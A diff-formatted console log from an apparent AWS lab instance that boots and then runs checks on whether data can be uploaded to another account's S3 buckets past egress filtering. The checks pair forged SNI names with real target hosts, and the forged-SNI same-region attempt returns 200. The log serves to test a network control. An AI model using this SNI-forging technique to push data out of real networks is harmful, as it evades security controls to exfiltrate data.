@@ -1,0 +1,267 @@
+[2J[01;01H[=3h[2J[01;01H[2J[01;01H[=3h[2J[01;01H[2J[01;01H[=3h[2J[01;01H[0m[35m[40m[2J[01;01H[=3h[2J[01;01H[0m[37m[40m  Booting `Amazon Linux (6.18.65-133.195.amzn2023.x86_64) 2023'
+
+
+[    2.801302] systemd[1]: modprobe@loop.service: Deactivated successfully.
+[    2.802428] systemd[1]: Finished modprobe@loop.service - Load Kernel Module loop.
+[    2.817582] systemd[1]: Started systemd-journald.service - Journal Service.
+[    2.821060] device-mapper: core: CONFIG_IMA_DISABLE_HTABLE is disabled. Duplicate IMA measurements will not be recorded in the IMA log.
+[    2.822663] device-mapper: uevent: version 1.0.3
+[    2.829831] device-mapper: ioctl: 4.50.0-ioctl (2025-04-28) initialised: dm-devel@lists.linux.dev
+[    2.831908] fuse: init (API version 7.45)
+[    2.882474] systemd-journald[1123]: Received client request to flush runtime journal.
+[    3.185521] RPC: Registered named UNIX socket transport module.
+[    3.186233] RPC: Registered udp transport module.
+[    3.186870] RPC: Registered tcp transport module.
+[    3.187500] RPC: Registered tcp-with-tls transport module.
+[    3.188251] RPC: Registered tcp NFSv4.1 backchannel transport module.
+[    3.295479] input: Power Button as /devices/platform/LNXPWRBN:00/input/input0
+[    3.296903] ACPI: button: Power Button [PWRF]
+[    3.297450] input: Sleep Button as /devices/platform/LNXSLPBN:00/input/input1
+[    3.300374] ACPI: button: Sleep Button [SLPF]
+[    3.315202] ena 0000:00:05.0: Elastic Network Adapter (ENA) v2.17.4g
+[    3.325805] ena 0000:00:05.0: ENA device version: 0.10
+[    3.326415] ena 0000:00:05.0: ENA controller version: 0.0.1 implementation version 1
+[    3.337959] i8042: PNP: PS/2 Controller [PNP0303:KBD,PNP0f13:MOU] at 0x60,0x64 irq 1,12
+[    3.339216] i8042: Warning: Keylock active
+[    3.341428] serio: i8042 KBD port at 0x60,0x64 irq 1
+[    3.341992] serio: i8042 AUX port at 0x60,0x64 irq 12
+[    3.408370] ena 0000:00:05.0: LLQ is not supported Fallback to host mode policy.
+[    3.422305] ena 0000:00:05.0: Elastic Network Adapter (ENA) found at mem 80400000, mac addr 02:ff:fd:08:21:33
+[    3.441908] ena 0000:00:05.0 ens5: renamed from eth0
+[    3.516877] nvme nvme0: using unchecked data buffer
+[    3.627577] zram_generator::config[1700]: zram0: system has too much memory (913MB), limit is 800MB, ignoring.
+[    5.079791] cloud-init[1855]: Cloud-init v. 22.2.2 running 'init' at Sun, 13 Dec 2026 20:13:39 +0000. Up 5.04 seconds.
+[    5.158186] cloud-init[1855]: ci-info: +++++++++++++++++++++++++++++++++++++++Net device info+++++++++++++++++++++++++++++++++++++++
+[    5.160433] cloud-init[1855]: ci-info: +--------+------+----------------------------+-----------------+--------+-------------------+
+[    5.162325] cloud-init[1855]: ci-info: | Device |  Up  |          Address           |       Mask      | Scope  |     Hw-Address    |
+[    5.164954] cloud-init[1855]: ci-info: +--------+------+----------------------------+-----------------+--------+-------------------+
+[    5.166985] cloud-init[1855]: ci-info: |  ens5  | True |         10.40.0.4          | 203.0.113.1 | global | 02:ff:fd:08:21:33 |
+[    5.168973] cloud-init[1855]: ci-info: |  ens5  | True | fe80::ff:fdff:fe08:2133/64 |        .        |  link  | 02:ff:fd:08:21:33 |
+[    5.170949] cloud-init[1855]: ci-info: |   lo   | True |         127.0.0.1          |    203.0.113.2    |  host  |         .         |
+[    5.172921] cloud-init[1855]: ci-info: |   lo   | True |          ::1/128           |        .        |  host  |         .         |
+[    5.174896] cloud-init[1855]: ci-info: +--------+------+----------------------------+-----------------+--------+-------------------+
+[    5.177146] cloud-init[1855]: ci-info: +++++++++++++++++++++++++++++Route IPv4 info+++++++++++++++++++++++++++++
+[    5.178844] cloud-init[1855]: ci-info: +-------+-------------+-----------+-----------------+-----------+-------+
+[    5.180722] cloud-init[1855]: ci-info: | Route | Destination |  Gateway  |     Genmask     | Interface | Flags |
+[    5.182459] cloud-init[1855]: ci-info: +-------+-------------+-----------+-----------------+-----------+-------+
+[    5.184090] cloud-init[1855]: ci-info: |   0   |   0.0.0.0   | 10.40.0.1 |     0.0.0.0     |    ens5   |   UG  |
+[    5.185896] cloud-init[1855]: ci-info: |   1   |  10.40.0.0  |  0.0.0.0  | 203.0.113.1 |    ens5   |   U   |
+[    5.187746] cloud-init[1855]: ci-info: |   2   |  10.40.0.1  |  0.0.0.0  | 203.0.113.3 |    ens5   |   UH  |
+[    5.189424] cloud-init[1855]: ci-info: |   3   |  10.40.0.2  |  0.0.0.0  | 203.0.113.3 |    ens5   |   UH  |
+[    5.191237] cloud-init[1855]: ci-info: +-------+-------------+-----------+-----------------+-----------+-------+
+[    5.193018] cloud-init[1855]: ci-info: +++++++++++++++++++Route IPv6 info+++++++++++++++++++
+[    5.194373] cloud-init[1855]: ci-info: +-------+-------------+---------+-----------+-------+
+[    5.195789] cloud-init[1855]: ci-info: | Route | Destination | Gateway | Interface | Flags |
+[    5.197093] cloud-init[1855]: ci-info: +-------+-------------+---------+-----------+-------+
+[    5.198387] cloud-init[1855]: ci-info: |   0   |  fe80::/64  |    ::   |    ens5   |   U   |
+[    5.200095] cloud-init[1855]: ci-info: |   2   |    local    |    ::   |    ens5   |   U   |
+[    5.201469] cloud-init[1855]: ci-info: |   3   |  multicast  |    ::   |    ens5   |   U   |
+[    5.202798] cloud-init[1855]: ci-info: +-------+-------------+---------+-----------+-------+
+[    6.017440] cloud-init[1855]: Generating public/private ed25519 key pair.
+[    6.018855] cloud-init[1855]: Your identification has been saved in /etc/ssh/ssh_host_ed25519_key
+[    6.020570] cloud-init[1855]: Your public key has been saved in /etc/ssh/ssh_host_ed25519_key.pub
+[    6.022226] cloud-init[1855]: The key fingerprint is:
+[    6.023213] cloud-init[1855]: SHA256:z3LQz9ckRNdNtXhNJozrYVHNrklUBcXGXaST1hYdoJw root@ip-10-40-0-4.ec2.internal
+[    6.025018] cloud-init[1855]: The key's randomart image is:
+[    6.026041] cloud-init[1855]: +--[ED25519 256]--+
+[    6.026955] cloud-init[1855]: |             =*&^|
+[    6.027962] cloud-init[1855]: |          . =.+O#|
+[    6.028898] cloud-init[1855]: |           E =*=+|
+[    6.029799] cloud-init[1855]: |         .  +ooo.|
+[    6.030718] cloud-init[1855]: |        S .o o.o.|
+[    6.031688] cloud-init[1855]: |         + o. o+ |
+[    6.032598] cloud-init[1855]: |        . + o . .|
+[    6.033479] cloud-init[1855]: |         o   .   |
+[    6.034340] cloud-init[1855]: |                 |
+[    6.035236] cloud-init[1855]: +----[SHA256]-----+
+[    6.036123] cloud-init[1855]: Generating public/private ecdsa key pair.
+[    6.037294] cloud-init[1855]: Your identification has been saved in /etc/ssh/ssh_host_ecdsa_key
+[    6.038803] cloud-init[1855]: Your public key has been saved in /etc/ssh/ssh_host_ecdsa_key.pub
+[    6.040426] cloud-init[1855]: The key fingerprint is:
+[    6.041382] cloud-init[1855]: SHA256:QTjqBICiinujZB8Iqc2UUlPHNM/tCel+uvjXv9bjakw root@ip-10-40-0-4.ec2.internal
+[    6.043146] cloud-init[1855]: The key's randomart image is:
+[    6.044170] cloud-init[1855]: +---[ECDSA 256]---+
+[    6.045067] cloud-init[1855]: |o.  .o+..        |
+[    6.045974] cloud-init[1855]: |o .. .+= o       |
+[    6.046865] cloud-init[1855]: |o o. . .* .      |
+[    6.047833] cloud-init[1855]: |.o oo  . + .     |
+[    6.048733] cloud-init[1855]: |* oo    S o      |
+[    6.049645] cloud-init[1855]: |==. .  .     E   |
+[    6.050563] cloud-init[1855]: |.=o.    . ..o  . |
+[    6.051465] cloud-init[1855]: |+ + .  . o. .o...|
+[    6.052413] cloud-init[1855]: |.o o  ..+o  .+=o.|
+[    6.053328] cloud-init[1855]: +----[SHA256]-----+
+[    6.554201] cloud-init[1943]: Cloud-init v. 22.2.2 running 'modules:config' at Sun, 13 Dec 2026 20:13:40 +0000. Up 6.47 seconds.
+[    7.097041] cloud-init[1954]: Cloud-init v. 22.2.2 running 'modules:final' at Sun, 13 Dec 2026 20:13:41 +0000. Up 7.04 seconds.
+[    7.277104] zram_generator::config[1987]: zram0: system has too much memory (913MB), limit is 800MB, ignoring.
+[    7.395707] cloud-init[1954]: Created symlink /etc/systemd/system/timers.target.wants/lab-checks.timer → /etc/systemd/system/lab-checks.timer.
+[    7.457372] zram_generator::config[2007]: zram0: system has too much memory (913MB), limit is 800MB, ignoring.
+ci-info: no authorized SSH keys fingerprints found for user ec2-user.
+<14>Dec 13 20:13:41 cloud-init: #############################################################
+<14>Dec 13 20:13:41 cloud-init: -----BEGIN SSH HOST KEY FINGERPRINTS-----
+<14>Dec 13 20:13:41 cloud-init: 256 SHA256:QTjqBICiinujZB8Iqc2UUlPHNM/tCel+uvjXv9bjakw root@ip-10-40-0-4.ec2.internal (ECDSA)
+<14>Dec 13 20:13:41 cloud-init: 256 SHA256:z3LQz9ckRNdNtXhNJozrYVHNrklUBcXGXaST1hYdoJw root@ip-10-40-0-4.ec2.internal (ED25519)
+<14>Dec 13 20:13:41 cloud-init: -----END SSH HOST KEY FINGERPRINTS-----
+<14>Dec 13 20:13:41 cloud-init: #############################################################
+-----BEGIN SSH HOST KEY KEYS-----
+ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBLxCF660MmaIx/bmFOdwolfOgmozID5O51LJNMy+uypHNpeLXYao9jL4BhdUsSEV7/spBCMWryXpE5DlONL7i8w= root@ip-10-40-0-4.ec2.internal
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMP0Dc9DMfnmlQtOHy9ZZb6wj3NqqeHyhXIoRks3Wi+R root@ip-10-40-0-4.ec2.internal
+-----END SSH HOST KEY KEYS-----
+[    7.660339] cloud-init[1954]: Cloud-init v. 22.2.2 finished at Sun, 13 Dec 2026 20:13:41 +0000. Datasource DataSourceEc2.  Up 7.65 seconds
+2026/12/13 20:13:42Z: Amazon SSM Agent v3.3.5828.0 is running
+2026/12/13 20:13:42Z: OsProductName: Amazon Linux
+2026/12/13 20:13:42Z: OsVersion: 2023
+
+Amazon Linux 2023.12.20261211
+Kernel 6.18.65-133.195.amzn2023.x86_64 on an x86_64 (-)
+ip-10-40-0-4 login: [   80.147761] lab-checks[2073]: step=2-exact-names instance=s3exfil-lab-workload started=20261213T201455Z
+[   80.147946] lab-checks[2073]: == Instance
+[   80.148158] lab-checks[2073]: $ cat /etc/amazon-linux-release
+[   80.154658] lab-checks[2073]: Amazon Linux release 2023.12.20261211 (Amazon Linux)
+[   80.156449] lab-checks[2073]: [exit 0, 3 ms]
+[   80.156861] lab-checks[2073]: $ ip -brief address
+[   80.160507] lab-checks[2073]: lo               UNKNOWN        127.0.0.1/8 ::1/128
+[   80.160707] lab-checks[2073]: ens5             UP             10.40.0.4/26 metric 512 fe80::ff:fdff:fe08:2133/64
+[   80.165865] lab-checks[2073]: [exit 0, 7 ms]
+[   80.166016] lab-checks[2073]: $ ip -4 route
+[   80.172367] lab-checks[2073]: default via 10.40.0.1 dev ens5 proto dhcp src 10.40.0.4 metric 512
+[   80.172529] lab-checks[2073]: 10.40.0.0/26 dev ens5 proto kernel scope link src 10.40.0.4 metric 512
+[   80.172735] lab-checks[2073]: 10.40.0.1 dev ens5 proto dhcp scope link src 10.40.0.4 metric 512
+[   80.172931] lab-checks[2073]: 10.40.0.2 dev ens5 proto dhcp scope link src 10.40.0.4 metric 512
+[   80.180091] lab-checks[2073]: [exit 0, 11 ms]
+[   80.181030] lab-checks[2073]: == The presigned URLs (read from SSM, not printed)
+[   81.256003] lab-checks[2073]: attempts: same-region same-region-forged-sni same-region-path-style same-region-http same-region-http-forged-host same-region-dualstack same-region-accelerate same-region-accelerate-forged-sni other-region other-region-forged-sni
+[   81.262984] lab-checks[2073]: == DNS: the addresses each name resolves to now (S3 answers from one shared pool, a different set each time)
+[   81.272870] lab-checks[2073]: s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com 198.51.100.103 192.0.2.47 198.18.0.13 198.18.0.14 198.18.0.15 198.18.0.16 192.0.2.137 198.18.0.17
+[   81.306473] lab-checks[2073]: s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com 198.18.0.18 203.0.113.85 198.18.0.19 198.18.0.20 198.18.0.21 198.18.0.22 198.18.0.23 198.18.0.24
+[   81.339726] lab-checks[2073]: s3.us-east-1.amazonaws.com                                       198.18.0.25 198.18.0.26 198.18.0.27 198.18.0.28 198.18.0.29 198.18.0.30 203.0.113.148 198.18.0.31
+[   81.372833] lab-checks[2073]: s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com 198.18.0.32 198.18.0.33 198.51.100.233 198.18.0.34 198.18.0.35 198.18.0.36 198.18.0.37 198.18.0.38
+[   81.406920] lab-checks[2073]: s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com 198.18.0.39
+[   81.439859] lab-checks[2073]: s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com 198.18.0.40 198.18.0.41 198.18.0.42 192.0.2.82 192.0.2.225 198.18.0.43 198.18.0.44 198.18.0.45
+[   81.443036] lab-checks[2073]: == Your bucket, with the instance's own role (AWS CLI)
+[   81.444456] lab-checks[2073]: $ aws s3api put-object --cli-connect-timeout 5 --cli-read-timeout 10 --bucket s3exfil-lab-yours-EXAMPLE4 --key uploads/2-exact-names/20261213T201455Z.txt --body /var/lib/lab-checks/payload.txt --query ETag --output text
+[   81.960045] lab-checks[2073]: "5b327988b39dba7ccc0ad141e0625ea2"
+[   82.046383] lab-checks[2073]: [exit 0, 601 ms]
+[   82.047374] lab-checks[2073]: == Their buckets, with presigned URLs from their account (curl)
+[   87.198044] lab-checks[2073]: same-region                        sni=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[   87.198220] lab-checks[2073]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[   87.198270] lab-checks[2073]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5006 milliseconds 000  5.007175
+[   87.605388] lab-checks[2073]: same-region-forged-sni             sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[   87.605566] lab-checks[2073]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[   87.605611] lab-checks[2073]:                                    curl_exit=0 result=200 198.18.0.46 0.128308
+[   92.714071] lab-checks[2073]: same-region-path-style             sni=s3.us-east-1.amazonaws.com
+[   92.714239] lab-checks[2073]:                                    host=s3.us-east-1.amazonaws.com
+[   92.714450] lab-checks[2073]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5001 milliseconds 000  5.002027
+[   97.773507] lab-checks[2073]: same-region-dualstack              sni=s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com
+[   97.773763] lab-checks[2073]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com
+[   97.773888] lab-checks[2073]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002722
+[  102.823138] lab-checks[2073]: same-region-accelerate             sni=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+[  102.825444] lab-checks[2073]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+[  102.827665] lab-checks[2073]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002700
+[  102.896233] lab-checks[2073]: same-region-accelerate-forged-sni  sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  102.898481] lab-checks[2073]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+[  102.900886] lab-checks[2073]:                                    curl_exit=0 result=403 198.18.0.47 0.026530 s3_error=AccessDenied (xAmznAuth cannot be null on this request)
+[  117.945553] lab-checks[2073]: same-region-http                   connect=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  117.945710] lab-checks[2073]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  117.945915] lab-checks[2073]:                                    curl_exit=28 result=curl: (28) Operation timed out after 15002 milliseconds with 0 bytes received 000 198.18.0.48 15.002552
+[  132.996130] lab-checks[2073]: same-region-http-forged-host       connect=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  132.996386] lab-checks[2073]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  132.996492] lab-checks[2073]:                                    curl_exit=28 result=curl: (28) Operation timed out after 15002 milliseconds with 0 bytes received 000 198.18.0.49 15.002346
+[  138.050215] lab-checks[2073]: other-region                       sni=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+[  138.052513] lab-checks[2073]:                                    host=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+[  138.054910] lab-checks[2073]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002854
+[  138.119506] lab-checks[2073]: other-region-forged-sni            sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  138.121947] lab-checks[2073]:                                    host=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+[  138.124165] lab-checks[2073]:                                    curl_exit=0 result=301 203.0.113.127 0.023243 s3_error=PermanentRedirect (The bucket you are attempting to access must be addressed using the specified endpoint. Please send all future requests to this endpoint.)
+[  138.127950] lab-checks[2073]: == Control: allowed SNI (Systems Manager) to an address resolved for your bucket (no upload)
+[  138.145807] lab-checks[2073]: control-sni-ip-mismatch            sni=ssm.us-east-1.amazonaws.com
+[  138.147370] lab-checks[2073]:                                    connect=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  138.149486] lab-checks[2073]:                                    curl_exit=60 result=curl: (60) SSL: no alternative certificate subject name matches target hostname 'ssm.us-east-1.amazonaws.com' More details here: https://curl.se/docs/sslcerts.html  curl failed to verify the legitimacy of the server and therefore could not establish a secure connection to it. To learn more about this situation and how to fix it, please visit the webpage mentioned above. 000  0.016552
+[  138.156021] lab-checks[2073]: == Package repositories (S3 buckets owned by AWS)
+[  138.157317] lab-checks[2073]: https://al2023-repos-$awsregion-de612dc2.s3$dualstack.$awsregion.$awsdomain/core/mirrors/$releasever/$basearch/$mirrorlist
+[  138.159555] lab-checks[2073]: https://al2023-repos-$awsregion-de612dc2.s3$dualstack.$awsregion.$awsdomain/core/mirrors/$releasever/SRPMS/$mirrorlist
+[  138.161788] lab-checks[2073]: $ timeout 60 dnf -q makecache --refresh --setopt=timeout=10 --setopt=retries=1
+[  198.160107] lab-checks[2073]: [exit 124, 60008 ms]
+[  198.160303] lab-checks[2073]: == Time sources
+[  198.160744] lab-checks[2073]: $ chronyc -n sources
+[  198.166161] lab-checks[2073]: MS Name/IP address         Stratum Poll Reach LastRx Last sample
+[  198.166310] lab-checks[2073]: ===============================================================================
+[  198.166514] lab-checks[2073]: ^* 169.254.169.123               3   4   377     6  +3675ns[+5308ns] +/-  382us
+[  198.166728] lab-checks[2073]: ^? 203.0.113.125                0   7     0     -     +0ns[   +0ns] +/-    0ns
+[  198.166948] lab-checks[2073]: ^? 203.0.113.4                  0   8     0     -     +0ns[   +0ns] +/-    0ns
+[  198.167159] lab-checks[2073]: ^? 203.0.113.7                  0   8     0     -     +0ns[   +0ns] +/-    0ns
+[  198.167372] lab-checks[2073]: ^? 203.0.113.248                    0   7     0     -     +0ns[   +0ns] +/-    0ns
+[  198.167645] lab-checks[2073]: ^? 203.0.113.249                0   8     0     -     +0ns[   +0ns] +/-    0ns
+[  198.167847] lab-checks[2073]: ^? 198.18.0.50                0   8     0     -     +0ns[   +0ns] +/-    0ns
+[  198.168058] lab-checks[2073]: ^? 203.0.113.5                   0   8     0     -     +0ns[   +0ns] +/-    0ns
+[  198.168269] lab-checks[2073]: ^? 203.0.113.247                0   7     0     -     +0ns[   +0ns] +/-    0ns
+[  198.183000] lab-checks[2073]: [exit 0, 19 ms]
+[  198.184539] lab-checks[2073]: finished=20261213T201653Z
+[  260.184072] lab-checks[2508]: step=2-exact-names instance=s3exfil-lab-workload started=20261213T201755Z
+[  260.186070] lab-checks[2508]: == Instance
+[  260.186807] lab-checks[2508]: $ cat /etc/amazon-linux-release
+[  260.188499] lab-checks[2508]: Amazon Linux release 2023.12.20261211 (Amazon Linux)
+[  260.190303] lab-checks[2508]: [exit 0, 3 ms]
+[  260.191067] lab-checks[2508]: $ ip -brief address
+[  260.194244] lab-checks[2508]: lo               UNKNOWN        127.0.0.1/8 ::1/128
+[  260.195566] lab-checks[2508]: ens5             UP             10.40.0.4/26 metric 512 fe80::ff:fdff:fe08:2133/64
+[  260.199824] lab-checks[2508]: [exit 0, 6 ms]
+[  260.199971] lab-checks[2508]: $ ip -4 route
+[  260.202275] lab-checks[2508]: default via 10.40.0.1 dev ens5 proto dhcp src 10.40.0.4 metric 512
+[  260.202492] lab-checks[2508]: 10.40.0.0/26 dev ens5 proto kernel scope link src 10.40.0.4 metric 512
+[  260.202681] lab-checks[2508]: 10.40.0.1 dev ens5 proto dhcp scope link src 10.40.0.4 metric 512
+[  260.202891] lab-checks[2508]: 10.40.0.2 dev ens5 proto dhcp scope link src 10.40.0.4 metric 512
+[  260.204778] lab-checks[2508]: [exit 0, 4 ms]
+[  260.205164] lab-checks[2508]: == The presigned URLs (read from SSM, not printed)
+[  260.832098] lab-checks[2508]: attempts: same-region same-region-forged-sni same-region-path-style same-region-http same-region-http-forged-host same-region-dualstack same-region-accelerate same-region-accelerate-forged-sni other-region other-region-forged-sni
+[  260.836372] lab-checks[2508]: == DNS: the addresses each name resolves to now (S3 answers from one shared pool, a different set each time)
+[  260.843460] lab-checks[2508]: s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com 198.18.0.51 198.18.0.52 198.18.0.53 198.18.0.54 198.18.0.55 198.18.0.56 198.18.0.57 198.18.0.58
+[  260.878327] lab-checks[2508]: s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com 198.18.0.59 198.51.100.41 198.18.0.60 203.0.113.98 198.18.0.61 198.18.0.62 198.18.0.63 198.18.0.64
+[  260.910906] lab-checks[2508]: s3.us-east-1.amazonaws.com                                       198.18.0.65 198.18.0.66 198.18.0.67 198.18.0.68 198.18.0.69 198.18.0.70 198.18.0.71 198.18.0.72
+[  260.943629] lab-checks[2508]: s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com 198.18.0.73 198.18.0.74 198.18.0.75 198.18.0.76 198.18.0.77 198.18.0.78 198.18.0.79 198.18.0.80
+[  260.978147] lab-checks[2508]: s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com 198.18.0.39
+[  261.010748] lab-checks[2508]: s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com 198.51.100.230 192.0.2.225 198.51.100.254 198.18.0.81 198.18.0.82 198.18.0.83 198.18.0.84 198.18.0.85
+[  261.010951] lab-checks[2508]: == Your bucket, with the instance's own role (AWS CLI)
+[  261.013145] lab-checks[2508]: $ aws s3api put-object --cli-connect-timeout 5 --cli-read-timeout 10 --bucket s3exfil-lab-yours-EXAMPLE4 --key uploads/2-exact-names/20261213T201755Z.txt --body /var/lib/lab-checks/payload.txt --query ETag --output text
+[  261.528449] lab-checks[2508]: "409098667756e1adb7d622f66d2462c6"
+[  261.610853] lab-checks[2508]: [exit 0, 593 ms]
+[  261.611053] lab-checks[2508]: == Their buckets, with presigned URLs from their account (curl)
+[  266.771210] lab-checks[2508]: same-region                        sni=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  266.771375] lab-checks[2508]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  266.771629] lab-checks[2508]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5010 milliseconds 000  5.010690
+[  267.184725] lab-checks[2508]: same-region-forged-sni             sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  267.185262] lab-checks[2508]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  267.185326] lab-checks[2508]:                                    curl_exit=0 result=200 198.18.0.86 0.106671
+[  272.379327] lab-checks[2508]: same-region-path-style             sni=s3.us-east-1.amazonaws.com
+[  272.379496] lab-checks[2508]:                                    host=s3.us-east-1.amazonaws.com
+[  272.379768] lab-checks[2508]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002432
+[  277.434423] lab-checks[2508]: same-region-dualstack              sni=s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com
+[  277.436988] lab-checks[2508]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com
+[  277.439317] lab-checks[2508]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002706
+[  282.484036] lab-checks[2508]: same-region-accelerate             sni=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+[  282.486442] lab-checks[2508]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+[  282.488796] lab-checks[2508]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5003 milliseconds 000  5.003659
+[  282.557591] lab-checks[2508]: same-region-accelerate-forged-sni  sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  282.559927] lab-checks[2508]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+[  282.562257] lab-checks[2508]:                                    curl_exit=0 result=403 198.18.0.87 0.027906 s3_error=AccessDenied (xAmznAuth cannot be null on this request)
+[  297.605481] lab-checks[2508]: same-region-http                   connect=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  297.605625] lab-checks[2508]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  297.605852] lab-checks[2508]:                                    curl_exit=28 result=curl: (28) Operation timed out after 15002 milliseconds with 0 bytes received 000 198.18.0.88 15.002114
+[  312.655982] lab-checks[2508]: same-region-http-forged-host       connect=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  312.658437] lab-checks[2508]:                                    host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+[  312.660717] lab-checks[2508]:                                    curl_exit=28 result=curl: (28) Operation timed out after 15002 milliseconds with 0 bytes received 000 198.18.0.89 15.002338
+[  317.705626] lab-checks[2508]: other-region                       sni=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+[  317.707949] lab-checks[2508]:                                    host=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+[  317.710182] lab-checks[2508]:                                    curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002976
+[  317.774767] lab-checks[2508]: other-region-forged-sni            sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  317.776976] lab-checks[2508]:                                    host=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+[  317.779181] lab-checks[2508]:                                    curl_exit=0 result=301 198.51.100.121 0.023024 s3_error=PermanentRedirect (The bucket you are attempting to access must be addressed using the specified endpoint. Please send all future requests to this endpoint.)
+[  317.783267] lab-checks[2508]: == Control: allowed SNI (Systems Manager) to an address resolved for your bucket (no upload)
+[  317.802250] lab-checks[2508]: control-sni-ip-mismatch            sni=ssm.us-east-1.amazonaws.com
+[  317.803874] lab-checks[2508]:                                    connect=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+[  317.806094] lab-checks[2508]:                                    curl_exit=60 result=curl: (60) SSL: no alternative certificate subject name matches target hostname 'ssm.us-east-1.amazonaws.com' More details here: https://curl.se/docs/sslcerts.html  curl failed to verify the legitimacy of the server and therefore could not establish a secure connection to it. To learn more about this situation and how to fix it, please visit the webpage mentioned above. 000  0.017682
+[  317.812814] lab-checks[2508]: == Package repositories (S3 buckets owned by AWS)
+[  317.814129] lab-checks[2508]: https://al2023-repos-$awsregion-de612dc2.s3$dualstack.$awsregion.$awsdomain/core/mirrors/$releasever/$basearch/$mirrorlist
+[  317.816380] lab-checks[2508]: https://al2023-repos-$awsregion-de612dc2.s3$dualstack.$awsregion.$awsdomain/core/mirrors/$releasever/SRPMS/$mirrorlist
+[  317.818555] lab-checks[2508]: $ timeout 60 dnf -q makecache --refresh --setopt=timeout=10 --setopt=retries=1
+
